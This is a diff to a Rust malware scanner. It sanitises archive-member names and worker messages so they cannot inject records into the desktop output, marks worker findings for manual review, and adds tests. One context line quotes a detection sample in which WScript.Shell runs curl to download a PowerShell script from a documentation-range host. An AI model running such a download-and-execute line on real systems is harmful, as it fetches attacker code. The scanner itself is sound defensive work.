@@ -558,15 +558,23 @@ fn main() {
                         );
                     }
                     let name = path.to_string_lossy();
-                    let mut hits = if is_archive(&name) || is_document(&name) {
-                        worker::check(&mut parser, path, sandbox, first_part(path), &bytes)
-                    } else {
-                        check(path, sandbox, false, &bytes)
-                    };
-                    let notes: Vec<(String, String)> = hits.iter().flat_map(|f| f.unchecked.iter().map(|why| (f.place(), why.clone()))).collect();
+                    let uses_worker = is_archive(&name) || is_document(&name);
+                    let mut hits =
+                        if uses_worker { worker::check(&mut parser, path, sandbox, first_part(path), &bytes) } else { check(path, sandbox, false, &bytes) };
+                    let mut notes: Vec<(String, String)> = hits
+                        .iter()
+                        .flat_map(|f| {
+                            f.unchecked.iter().map(|why| {
+                                let at = if why == worker::UNVERIFIED { path.display().to_string() } else { f.place() };
+                                (at, why.clone())
+                            })
+                        })
+                        .collect();
+                    notes.sort();
+                    notes.dedup();
                     if live {
-                        // Path and why, split by a character no Windows path can contain.
-                        notes.iter().for_each(|(at, why)| println!("?{at}|{}", issue_message(why)));
+                        // Archive member names and worker messages must stay on one physical line.
+                        notes.iter().for_each(|(at, why)| println!("{}", live_issue(at, why)));
                     }
                     lock(&unchecked).extend(notes);
                     hits.retain(|f| f.score >= SUSPICIOUS);
@@ -589,7 +597,9 @@ fn main() {
                     }
                     if live {
                         // Path, score and details, split by characters no Windows path can contain.
-                        hits.iter().for_each(|f| println!("!{}|{}|{}", f.path.display(), f.score, finding_json(f)));
+                        // The desktop requires a manual decision for worker observations.
+                        let prefix = if uses_worker { '~' } else { '!' };
+                        hits.iter().for_each(|f| println!("{prefix}{}|{}|{}", f.path.display(), f.score, finding_json(f)));
                     }
                     lock(&found).extend(hits);
                     completed[index].store(true, Relaxed);
@@ -862,6 +872,12 @@ fn issue_label(reason: &str) -> &'static str {
 
 fn issue_key(reason: &str) -> &'static str {
     issue_status(reason).key()
+}
+
+fn live_issue(at: &str, reason: &str) -> String {
+    let place = at.replace(['\r', '\n', '|'], " ");
+    let message = issue_message(reason).replace(['\r', '\n'], " ");
+    format!("?{place}|{message}")
 }
 
 fn issue_message(reason: &str) -> String {
@@ -3180,6 +3196,38 @@ new ActiveXObject('WScript.Shell').Run('curl -o a.ps1 http://203.0.113.7/a.ps1')
         assert!(is_own_report(html.as_bytes()));
         let tampered = html.replacen(r#""roots":"#, r#""x":"<script>","roots":"#, 1);
         assert!(!is_own_report(tampered.as_bytes()));
+    }
+
+    #[test]
+    fn worker_notes_cannot_insert_desktop_records() {
+        let line = live_issue("file.zip > a|b\n!extra", "unsupported: member\r\n!other");
+        assert_eq!(line, "?file.zip > a b !extra|unsupported: member  !other");
+    }
+
+    #[test]
+    fn worker_findings_and_dashboard_keep_detection_separate_from_coverage() {
+        let path = PathBuf::from(r#"C:\samples\archive.zip"#);
+        let finding = Finding {
+            path: path.clone(),
+            inside: "invoice.js".into(),
+            score: MALWARE,
+            reasons: vec![(MALWARE, "runs commands".into(), "T1059")],
+            unchecked: vec![worker::UNVERIFIED.into()],
+            ..Finding::default()
+        };
+        let html = dashboard(
+            &[PathBuf::from(r#"C:\samples"#)],
+            std::slice::from_ref(&path),
+            1,
+            Duration::from_secs(1),
+            &[finding],
+            &[(path.display().to_string(), worker::UNVERIFIED.into())],
+        );
+        assert!(html.contains("\"complete\":false"));
+        assert!(html.contains("\"fully_scanned_files\":0"));
+        assert!(html.contains("\"partially_scanned\":1"));
+        assert!(html.contains("\"inspection_status\":\"partially_scanned\""));
+        assert!(html.contains("\"score\":5"));
     }
 
     #[test]
